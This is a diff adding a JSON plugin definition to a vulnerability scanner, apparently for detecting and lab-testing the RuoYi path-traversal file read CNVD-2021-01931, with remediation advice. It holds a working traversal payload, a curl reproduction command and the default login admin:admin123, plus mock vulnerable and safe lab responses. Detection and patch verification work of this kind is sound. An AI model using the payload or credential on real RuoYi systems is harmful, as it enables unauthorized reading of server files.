@@ -1,0 +1,124 @@
+{
+  "schema": 1,
+  "id": "cnvd_2021_01931_file_read",
+  "template": "path_traversal_read",
+  "name": "若依后台任意文件读取（路径穿越）",
+  "cve": "CNVD-2021-01931",
+  "cve_published": "",
+  "source": "CNVD",
+  "framework": "ruoyi",
+  "severity": "high",
+  "category": "vuln",
+  "vuln_type": "lfi",
+  "affected_versions": ">=3.0,<4.5.1",
+  "cvss_vector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N",
+  "compliance": "等保2.0:8.1.3;OWASP:A01:2021",
+  "module_filename": "cnvd_2021_01931_file_read.py",
+  "class_name": "Cnvd202101931FileReadPlugin",
+  "description": "RuoYi < v4.5.1 的 GET /common/download/resource 未校验 resource 参数中的 ../，登录后可路径穿越读取 uploadPath 之外的本机文件（CNVD-2021-01931）",
+  "fix": "升级到 RuoYi v4.5.1+（官方提交 18f6366f2e 增加 FileUtils.checkAllowDownload 拦截 .. 与扩展名白名单）",
+  "fix_detail": "【升级方案】升级 RuoYi 至 v4.5.1 及以上\n【代码修复】CommonController.resourceDownload 调用 FileUtils.checkAllowDownload(resource)，拒绝包含 .. 的路径并校验扩展名白名单\n【配置加固】将 ruoyi.profile 指向独立目录并限制进程文件系统权限\n【WAF 规则】拦截 /common/download/resource 中 resource 参数包含 ../ 的请求\n【合规】OWASP A01:2021 失效的访问控制；等保2.0 8.1.3 访问控制",
+  "reproduce": "# 1. 用任意已登录后台账号登录（本机验证用 admin:admin123）\n# 2. 请求 download/resource，resource 指向 uploadPath 上级的标记文件\ncurl -b c.txt 'http://target/common/download/resource?resource=/profile/../factory_traversal_marker.txt'\n# 预期（漏洞版）：返回标记文件内容\n# 预期（修复版）：checkAllowDownload 拒绝，响应无文件内容",
+  "probe": {
+    "endpoint": "/common/download/resource",
+    "param_name": "resource",
+    "payload": "/profile/../factory_traversal_marker.txt",
+    "marker": "RUOYI_FACTORY_TRAVERSAL_MARKER_20261227"
+  },
+  "validation": {
+    "surface_account": "admin:admin123"
+  },
+  "lab_case": {
+    "schema": 1,
+    "id": "lab_cnvd_2021_01931_file_read",
+    "description": "本地草稿靶场：vuln 模式 /common/download/resource 返回越界标记文件内容；safe 模式返回空响应模拟 checkAllowDownload 拒绝",
+    "truth_provenance": "独立真值证据清单 plugin_factory/truth_evidence/cnvd_2021_01931_file_read/manifest.json：CNVD-2021-01931 公开公告/复现资料 + 官方修复提交 18f6366f2e 补丁 + v4.5.0/v4.5.1 源码快照 + 真实目标双向响应抓包；靶场自洽与真实目标已验证为两个独立状态。",
+    "truth_evidence": {
+      "manifest": "plugin_factory/truth_evidence/cnvd_2021_01931_file_read/manifest.json"
+    },
+    "modes": {
+      "vuln": {
+        "expected_status": "CONFIRMED",
+        "routes": [
+          {
+            "method": "GET",
+            "path": "/login",
+            "status": 401,
+            "json": {
+              "code": 401,
+              "msg": "请先登录"
+            }
+          },
+          {
+            "method": "POST",
+            "path": "/login",
+            "status": 200,
+            "json": {
+              "code": 200,
+              "msg": "操作成功",
+              "token": "eyJhbGciOiJIUzI1NiJ9.ruoyi-lab-signature"
+            }
+          },
+          {
+            "method": "GET",
+            "path": "/captcha/captchaImage",
+            "status": 200,
+            "json": {
+              "code": 200,
+              "captchaEnabled": false,
+              "msg": "操作成功"
+            }
+          },
+          {
+            "method": "GET",
+            "path": "/common/download/resource",
+            "status": 200,
+            "content_type": "application/octet-stream",
+            "body": "RUOYI_FACTORY_TRAVERSAL_MARKER_20261227\n"
+          }
+        ]
+      },
+      "safe": {
+        "expected_status": "SAFE",
+        "routes": [
+          {
+            "method": "GET",
+            "path": "/login",
+            "status": 401,
+            "json": {
+              "code": 401,
+              "msg": "请先登录"
+            }
+          },
+          {
+            "method": "POST",
+            "path": "/login",
+            "status": 200,
+            "json": {
+              "code": 200,
+              "msg": "操作成功",
+              "token": "eyJhbGciOiJIUzI1NiJ9.ruoyi-lab-signature"
+            }
+          },
+          {
+            "method": "GET",
+            "path": "/captcha/captchaImage",
+            "status": 200,
+            "json": {
+              "code": 200,
+              "captchaEnabled": false,
+              "msg": "操作成功"
+            }
+          },
+          {
+            "method": "GET",
+            "path": "/common/download/resource",
+            "status": 200,
+            "content_type": "text/plain; charset=utf-8",
+            "body": ""
+          }
+        ]
+      }
+    }
+  }
+}
